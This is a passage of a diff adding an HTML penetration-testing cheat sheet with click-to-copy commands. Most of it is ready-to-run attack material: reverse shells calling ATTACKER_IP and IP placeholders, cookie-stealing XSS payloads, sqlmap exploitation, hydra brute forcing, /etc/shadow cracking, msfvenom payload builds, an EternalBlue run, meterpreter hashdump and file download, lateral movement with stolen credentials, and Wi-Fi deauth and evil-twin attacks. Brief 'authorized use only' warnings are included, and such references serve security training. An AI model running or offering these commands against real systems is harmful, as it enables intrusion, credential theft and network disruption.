+          <span class="prompt">$ </span>nmap <span class="flag">--script http-enum 192.168.1.10</span>
+          <span class="comment"># HTTP enumeration</span>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- WEB TESTING -->
+  <section class="section" id="web">
+    <div class="section-header">
+      <span class="section-icon">🌐</span>
+      <h2>WEB APPLICATION TESTING</h2>
+      <div class="section-line"></div>
+    </div>
+    <div class="cards-grid">
+
+      <div class="card">
+        <div class="card-title">DIRECTORY FUZZING</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>gobuster dir <span class="flag">-u http://target.com -w /usr/share/wordlists/dirb/common.txt</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>ffuf <span class="flag">-u http://target.com/FUZZ -w wordlist.txt</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>dirb <span class="flag">http://target.com</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>feroxbuster <span class="flag">-u http://target.com</span>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">SQL INJECTION</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>sqlmap <span class="flag">-u "http://target.com/page?id=1"</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>sqlmap <span class="flag">-u "http://target.com/page?id=1" --dbs</span>
+          <span class="comment"># Enumerate databases</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>sqlmap <span class="flag">-u "http://target.com/page?id=1" -D dbname --tables</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>sqlmap <span class="flag">-r request.txt --level=5 --risk=3</span>
+        </div>
+        <p class="desc">Automated SQL injection detection and exploitation tool. Always test on authorized targets.</p>
+      </div>
+
+      <div class="card">
+        <div class="card-title">BURP SUITE WORKFLOW</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>burpsuite
+          <span class="comment"># Launch Burp Suite</span>
+        </div>
+        <p class="desc">Intercept → Modify → Repeat → Intruder → Scanner</p>
+        <br>
+        <p class="desc">Key modules: Proxy, Repeater, Intruder, Scanner, Decoder, Comparer. Use Intruder for fuzzing parameters and Repeater for manual testing.</p>
+        <div style="margin-top:10px;">
+          <span class="tag tag-blue">XSS</span>
+          <span class="tag tag-red">SQLi</span>
+          <span class="tag tag-yellow">CSRF</span>
+          <span class="tag tag-green">SSRF</span>
+          <span class="tag tag-blue">IDOR</span>
+          <span class="tag tag-red">XXE</span>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">XSS TESTING PAYLOADS</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          &lt;script&gt;alert('XSS')&lt;/script&gt;
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          &lt;img src=x onerror=alert(1)&gt;
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          &lt;svg onload=alert(document.cookie)&gt;
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>dalfox <span class="flag">url http://target.com/page?q=</span>
+          <span class="comment"># XSS scanner</span>
+        </div>
+        <p class="desc">Cross-site scripting payloads for testing input validation. Use on authorized targets only.</p>
+      </div>
+
+      <div class="card">
+        <div class="card-title">WEB RECON</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>whatweb <span class="flag">http://target.com</span>
+          <span class="comment"># Identify technologies</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>wafw00f <span class="flag">http://target.com</span>
+          <span class="comment"># Detect WAF</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>curl <span class="flag">-I http://target.com</span>
+          <span class="comment"># Get HTTP headers</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>wpscan <span class="flag">--url http://target.com</span>
+          <span class="comment"># WordPress scanner</span>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">OWASP TOP 10 SUMMARY</div>
+        <p class="desc">The 10 most critical web app security risks:</p>
+        <div style="margin-top:8px;">
+          <span class="tag tag-red">A01 Broken Access Control</span>
+          <span class="tag tag-red">A02 Cryptographic Failures</span>
+          <span class="tag tag-red">A03 Injection</span>
+          <span class="tag tag-red">A04 Insecure Design</span>
+          <span class="tag tag-yellow">A05 Security Misconfiguration</span>
+          <span class="tag tag-yellow">A06 Vulnerable Components</span>
+          <span class="tag tag-yellow">A07 Auth Failures</span>
+          <span class="tag tag-blue">A08 Data Integrity Failures</span>
+          <span class="tag tag-blue">A09 Logging Failures</span>
+          <span class="tag tag-green">A10 SSRF</span>
+        </div>
+      </div>
+
+    </div>
+  </section>
+
+  <!-- PASSWORD -->
+  <section class="section" id="password">
+    <div class="section-header">
+      <span class="section-icon">🔑</span>
+      <h2>PASSWORD ATTACKS</h2>
+      <div class="section-line"></div>
+    </div>
+    <div class="cards-grid">
+
+      <div class="card">
+        <div class="card-title">HASHCAT — GPU CRACKING</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>hashcat <span class="flag">-m 0 hash.txt wordlist.txt</span>
+          <span class="comment"># MD5</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>hashcat <span class="flag">-m 1000 hash.txt wordlist.txt</span>
+          <span class="comment"># NTLM</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>hashcat <span class="flag">-m 1800 hash.txt wordlist.txt</span>
+          <span class="comment"># SHA-512crypt</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>hashcat <span class="flag">-m 3200 hash.txt wordlist.txt</span>
+          <span class="comment"># bcrypt</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>hashcat <span class="flag">-m 0 hash.txt -a 3 ?a?a?a?a?a?a</span>
+          <span class="comment"># Brute force mask</span>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">JOHN THE RIPPER</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>john <span class="flag">hash.txt</span>
+          <span class="comment"># Auto-detect hash</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>john <span class="flag">--wordlist=/usr/share/wordlists/rockyou.txt hash.txt</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>john <span class="flag">--show hash.txt</span>
+          <span class="comment"># Show cracked passwords</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>unshadow <span class="flag">/etc/passwd /etc/shadow &gt; combined.txt</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>zip2john <span class="flag">file.zip &gt; zip.hash</span>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">HYDRA — ONLINE BRUTE FORCE</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>hydra <span class="flag">-l admin -P rockyou.txt ssh://192.168.1.10</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>hydra <span class="flag">-L users.txt -P pass.txt ftp://192.168.1.10</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>hydra <span class="flag">-l admin -P pass.txt 192.168.1.10 http-post-form "/login:user=^USER^&pass=^PASS^:F=wrong"</span>
+        </div>
+        <p class="desc">Online password brute force tool supporting SSH, FTP, HTTP, RDP, SMB, and 50+ protocols.</p>
+      </div>
+
+      <div class="card">
+        <div class="card-title">WORDLISTS</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          /usr/share/wordlists/<span class="flag">rockyou.txt</span>
+          <span class="comment"># 14M passwords</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          /usr/share/wordlists/dirb/<span class="flag">common.txt</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>crunch <span class="flag">8 8 abcdefghijklmnopqrstuvwxyz</span>
+          <span class="comment"># Generate wordlist</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>cewl <span class="flag">http://target.com -w wordlist.txt</span>
+          <span class="comment"># Scrape custom wordlist</span>
+        </div>
+      </div>
+
+    </div>
+  </section>
+
+  <!-- EXPLOITATION -->
+  <section class="section" id="exploit">
+    <div class="section-header">
+      <span class="section-icon">💥</span>
+      <h2>EXPLOITATION TECHNIQUES</h2>
+      <div class="section-line"></div>
+    </div>
+    <div class="cards-grid">
+
+      <div class="card">
+        <div class="card-title">REVERSE SHELLS</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          bash <span class="flag">-i &gt;&amp; /dev/tcp/ATTACKER_IP/4444 0&gt;&amp;1</span>
+          <span class="comment"># Bash reverse shell</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          python3 <span class="flag">-c 'import socket,subprocess,os;s=socket.socket();s.connect(("IP",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh"])'</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          php <span class="flag">-r '$sock=fsockopen("IP",4444);exec("/bin/sh -i &lt;&amp;3 &gt;&amp;3 2&gt;&amp;3");'</span>
+        </div>
+        <p class="desc">Only use on authorized machines. Set up a listener first with netcat.</p>
+      </div>
+
+      <div class="card">
+        <div class="card-title">NETCAT — THE SWISS ARMY KNIFE</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>nc <span class="flag">-lvnp 4444</span>
+          <span class="comment"># Listen for connections</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>nc <span class="flag">192.168.1.10 4444</span>
+          <span class="comment"># Connect to host</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>nc <span class="flag">-lvnp 4444 &gt; file.txt</span>
+          <span class="comment"># Receive file</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>nc <span class="flag">192.168.1.10 4444 &lt; file.txt</span>
+          <span class="comment"># Send file</span>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">SHELL UPGRADES</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          python3 <span class="flag">-c 'import pty;pty.spawn("/bin/bash")'</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="comment"># Then press Ctrl+Z, then:</span>
+          stty <span class="flag">raw -echo; fg</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          export <span class="flag">TERM=xterm</span>
+        </div>
+        <p class="desc">Upgrade a dumb shell to a fully interactive TTY with arrow keys, tab completion, and Ctrl+C support.</p>
+      </div>
+
+    </div>
+  </section>
+
+  <!-- METASPLOIT -->
+  <section class="section" id="metasploit">
+    <div class="section-header">
+      <span class="section-icon">🚀</span>
+      <h2>METASPLOIT FRAMEWORK</h2>
+      <div class="section-line"></div>
+    </div>
+
+    <div class="info-box" style="margin-bottom:20px;">
+      <h3>THE WORLD'S MOST USED PENETRATION TESTING FRAMEWORK</h3>
+      <p>Metasploit provides a comprehensive platform for developing, testing, and executing exploits. It includes hundreds of modules for every stage of a pentest.</p>
+    </div>
+
+    <div class="cards-grid">
+      <div class="card">
+        <div class="card-title">BASIC WORKFLOW</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>msfconsole
+          <span class="comment"># Start Metasploit</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          msf &gt; search <span class="flag">eternalblue</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          msf &gt; use <span class="flag">exploit/windows/smb/ms17_010_eternalblue</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          msf &gt; show options
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          msf &gt; set <span class="flag">RHOSTS 192.168.1.10</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          msf &gt; set <span class="flag">LHOST 192.168.1.5</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          msf &gt; run
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">MSFVENOM — PAYLOAD GENERATOR</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>msfvenom <span class="flag">-p windows/x64/meterpreter/reverse_tcp LHOST=IP LPORT=4444 -f exe &gt; shell.exe</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>msfvenom <span class="flag">-p linux/x64/shell_reverse_tcp LHOST=IP LPORT=4444 -f elf &gt; shell</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>msfvenom <span class="flag">-p php/meterpreter_reverse_tcp LHOST=IP LPORT=4444 -f raw &gt; shell.php</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>msfvenom <span class="flag">-l payloads</span>
+          <span class="comment"># List all payloads</span>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">METERPRETER COMMANDS</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          meterpreter &gt; <span class="flag">sysinfo</span>
+          <span class="comment"># System information</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          meterpreter &gt; <span class="flag">getuid</span>
+          <span class="comment"># Current user</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          meterpreter &gt; <span class="flag">getsystem</span>
+          <span class="comment"># Attempt privilege escalation</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          meterpreter &gt; <span class="flag">hashdump</span>
+          <span class="comment"># Dump password hashes</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          meterpreter &gt; <span class="flag">shell</span>
+          <span class="comment"># Drop to system shell</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          meterpreter &gt; <span class="flag">download /etc/passwd</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          meterpreter &gt; <span class="flag">screenshot</span>
+        </div>
+      </div>
+
+    </div>
+  </section>
+
+  <!-- POST EXPLOIT -->
+  <section class="section" id="post">
+    <div class="section-header">
+      <span class="section-icon">🏴</span>
+      <h2>POST-EXPLOITATION</h2>
+      <div class="section-line"></div>
+    </div>
+    <div class="cards-grid">
+
+      <div class="card">
+        <div class="card-title">LINUX PRIV ESC</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>sudo <span class="flag">-l</span>
+          <span class="comment"># Check sudo permissions</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>find <span class="flag">/ -perm -u=s -type f 2&gt;/dev/null</span>
+          <span class="comment"># SUID files</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>crontab <span class="flag">-l</span>
+          <span class="comment"># List cron jobs</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>cat <span class="flag">/etc/passwd</span>
+          <span class="comment"># User accounts</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>./linpeas.sh
+          <span class="comment"># Automated priv esc check</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>./linux-exploit-suggester.sh
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">WINDOWS PRIV ESC</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          C:\&gt; <span class="flag">whoami /priv</span>
+          <span class="comment"># Check privileges</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          C:\&gt; <span class="flag">systeminfo</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          C:\&gt; <span class="flag">net user</span>
+          <span class="comment"># List users</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          C:\&gt; <span class="flag">net localgroup administrators</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          PS&gt; <span class="flag">.\winPEAS.exe</span>
+          <span class="comment"># Automated priv esc</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          PS&gt; <span class="flag">.\PowerUp.ps1</span>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">LATERAL MOVEMENT</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>ssh <span class="flag">-i key.pem user@192.168.1.10</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>evil-winrm <span class="flag">-i 192.168.1.10 -u admin -p password</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>impacket-psexec <span class="flag">admin:password@192.168.1.10</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>crackmapexec <span class="flag">smb 192.168.1.0/24 -u admin -p password</span>
+        </div>
+      </div>
+
+    </div>
+  </section>
+
+  <!-- WIRELESS -->
+  <section class="section" id="wireless">
+    <div class="section-header">
+      <span class="section-icon">📶</span>
+      <h2>WIRELESS SECURITY TESTING</h2>
+      <div class="section-line"></div>
+    </div>
+
+    <div class="info-box" style="margin-bottom:20px; border-color: rgba(255,68,68,0.3);">
+      <h3 style="color: var(--accent3);">⚠ LEGAL WARNING</h3>
+      <p>Wireless testing without explicit written authorization from the network owner is illegal. This information is for educational purposes and authorized testing only.</p>
+    </div>
+
+    <div class="cards-grid">
+      <div class="card">
+        <div class="card-title">AIRCRACK-NG SUITE</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>airmon-ng <span class="flag">start wlan0</span>
+          <span class="comment"># Enable monitor mode</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>airodump-ng <span class="flag">wlan0mon</span>
+          <span class="comment"># Scan for networks</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>airodump-ng <span class="flag">-c 6 --bssid XX:XX:XX -w capture wlan0mon</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>aircrack-ng <span class="flag">-w rockyou.txt capture.cap</span>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">EVIL TWIN & DEAUTH</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>aireplay-ng <span class="flag">--deauth 10 -a BSSID wlan0mon</span>
+          <span class="comment"># Deauth attack</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>hostapd-wpe <span class="flag">hostapd.conf</span>
+          <span class="comment"># WPA Enterprise attack</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>wifite
+          <span class="comment"># Automated wireless attack tool</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>hcxdumptool <span class="flag">-o capture.pcapng -i wlan0mon</span>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- FORENSICS -->
+  <section class="section" id="forensics">
+    <div class="section-header">
+      <span class="section-icon">🔬</span>
+      <h2>DIGITAL FORENSICS</h2>
+      <div class="section-line"></div>
+    </div>
+    <div class="cards-grid">
+
+      <div class="card">
+        <div class="card-title">FILE ANALYSIS</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>file <span class="flag">suspicious.file</span>
+          <span class="comment"># Identify file type</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>strings <span class="flag">suspicious.file</span>
+          <span class="comment"># Extract readable strings</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>xxd <span class="flag">suspicious.file | head</span>
+          <span class="comment"># Hex dump</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>binwalk <span class="flag">suspicious.file</span>
+          <span class="comment"># Extract embedded files</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>exiftool <span class="flag">image.jpg</span>
+          <span class="comment"># Extract metadata</span>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">DISK IMAGING</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>dd <span class="flag">if=/dev/sda of=disk.img bs=512</span>
+          <span class="comment"># Create disk image</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>autopsy
+          <span class="comment"># GUI forensics suite</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>foremost <span class="flag">-i disk.img -o output/</span>
+          <span class="comment"># File carving</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>volatility <span class="flag">-f memory.dmp imageinfo</span>
+          <span class="comment"># Memory analysis</span>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">STEGANOGRAPHY</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>steghide <span class="flag">extract -sf image.jpg</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>stegseek <span class="flag">image.jpg rockyou.txt</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>zsteg <span class="flag">image.png</span>
+          <span class="comment"># PNG/BMP steg analysis</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>stegoveritas <span class="flag">image.jpg</span>
+          <span class="comment"># All-in-one steg tool</span>
+        </div>
+      </div>
+
+    </div>
+  </section>
+
+  <!-- NETWORKING -->
+  <section class="section" id="network">
+    <div class="section-header">
+      <span class="section-icon">🔌</span>
+      <h2>NETWORKING COMMANDS</h2>
+      <div class="section-line"></div>
+    </div>
+    <div class="cards-grid">
+
+      <div class="card">
+        <div class="card-title">TRAFFIC ANALYSIS</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>tcpdump <span class="flag">-i eth0 -w capture.pcap</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>tcpdump <span class="flag">-i eth0 port 80</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>wireshark
+          <span class="comment"># GUI packet analyzer</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>tshark <span class="flag">-r capture.pcap -Y "http"</span>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">TUNNELING & PIVOTING</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>ssh <span class="flag">-L 8080:192.168.1.10:80 user@jumphost</span>
+          <span class="comment"># Local port forward</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>ssh <span class="flag">-R 4444:localhost:4444 user@jumphost</span>
+          <span class="comment"># Remote port forward</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>proxychains <span class="flag">nmap -sT 192.168.2.0/24</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>chisel <span class="flag">server -p 8080 --reverse</span>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">NETWORK TOOLS</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>ifconfig
+          <span class="comment"># Network interfaces</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>ip a
+          <span class="comment"># Modern network info</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>netstat <span class="flag">-tulpn</span>
+          <span class="comment"># Open ports & services</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>ss <span class="flag">-tulpn</span>
+          <span class="comment"># Socket statistics</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>traceroute <span class="flag">target.com</span>
+        </div>
+      </div>
+
+    </div>
+  </section>
+
+  <!-- LINUX ESSENTIALS -->
+  <section class="section" id="linux">
+    <div class="section-header">
+      <span class="section-icon">🐧</span>
